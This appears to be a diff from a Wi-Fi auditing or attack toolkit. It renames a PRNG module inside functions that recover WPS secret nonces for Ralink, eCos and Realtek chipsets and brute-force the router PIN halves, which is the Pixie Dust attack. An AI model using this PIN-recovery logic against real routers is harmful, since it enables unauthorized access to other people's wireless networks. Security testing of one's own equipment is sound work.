@@ -10,7 +10,8 @@ from dataclasses import dataclass
 from enum import Enum, auto
 from typing import Iterable, List, Optional, Tuple
 
-from wifit3.campaigns.wps import pins, pixie_prng
+from wifit3.campaigns.wps import pins
+from wifit3.crack import prng
 from wifit3.dot11.wsc import crypto as wc
 
 
@@ -158,7 +159,7 @@ def _static_secret_pairs(bundle: PixieBundle) -> Tuple[SecretPair, ...]:
 
 def _recover_ralink(oracle: _HalfOracle) -> Optional[str]:
     """Try Ralink secret pairs generated both before and after the captured enrollee nonce."""
-    secret_pairs = pixie_prng.ralink_recover_pairs(oracle.bundle.e_nonce)
+    secret_pairs = prng.ralink_recover_pairs(oracle.bundle.e_nonce)
     if secret_pairs is None:
         return None
     for secrets in secret_pairs:
@@ -170,17 +171,17 @@ def _recover_ralink(oracle: _HalfOracle) -> Optional[str]:
 
 def _recover_ecos_simple(oracle: _HalfOracle, max_counter: int) -> Optional[str]:
     """eCos simple: sweep the 25-bit seed for E-S1/E-S2, then brute the PIN halves."""
-    secrets = pixie_prng.ecos_simple_recover(oracle.bundle.e_nonce, max_counter)
+    secrets = prng.ecos_simple_recover(oracle.bundle.e_nonce, max_counter)
     return _recover_with_secret_pair(oracle, secrets) if secrets is not None else None
 
 
 def _recover_ecos_simplest(oracle: _HalfOracle, max_counter: int) -> Optional[str]:
-    secrets = pixie_prng.ecos_simplest_recover(oracle.bundle.e_nonce, max_counter)
+    secrets = prng.ecos_simplest_recover(oracle.bundle.e_nonce, max_counter)
     return _recover_with_secret_pair(oracle, secrets) if secrets is not None else None
 
 
 def _recover_ecos_knuth(oracle: _HalfOracle, max_counter: int) -> Optional[str]:
-    secrets = pixie_prng.ecos_knuth_recover(oracle.bundle.e_nonce, max_counter)
+    secrets = prng.ecos_knuth_recover(oracle.bundle.e_nonce, max_counter)
     return _recover_with_secret_pair(oracle, secrets) if secrets is not None else None
 
 
@@ -194,7 +195,7 @@ def _recover_rtl819x(oracle: _HalfOracle, rtl_window: Optional[Tuple[int, int]])
     if nonce[0] & 0x80 or nonce[4] & 0x80 or nonce[8] & 0x80 or nonce[12] & 0x80:
         return _Found()
     start, end = rtl_window if rtl_window is not None else _default_rtl_window()
-    nonce_seed = pixie_prng.find_glibc_nonce_seed(nonce, start, end)
+    nonce_seed = prng.find_glibc_nonce_seed(nonce, start, end)
     if nonce_seed is None:
         return _Found()
 
@@ -203,7 +204,7 @@ def _recover_rtl819x(oracle: _HalfOracle, rtl_window: Optional[Tuple[int, int]])
     for dist in range(_RTL_ES1_SPAN + 1):
         candidates = (nonce_seed,) if dist == 0 else (nonce_seed + dist, nonce_seed - dist)
         for cand in candidates:
-            found = _find_first_half(oracle, pixie_prng.glibc_nonce(cand))
+            found = _find_first_half(oracle, prng.glibc_nonce(cand))
             if found is not None:
                 first4, s1_seed = found, cand
                 break
@@ -213,7 +214,7 @@ def _recover_rtl819x(oracle: _HalfOracle, rtl_window: Optional[Tuple[int, int]])
         return _Found()
 
     for j in range(_RTL_ES2_SPAN):
-        pin = _find_second_half(oracle, pixie_prng.glibc_nonce(s1_seed + j), first4)
+        pin = _find_second_half(oracle, prng.glibc_nonce(s1_seed + j), first4)
         if pin is not None:
             return _Found(pin=pin)
     return _Found(first_half=first4)
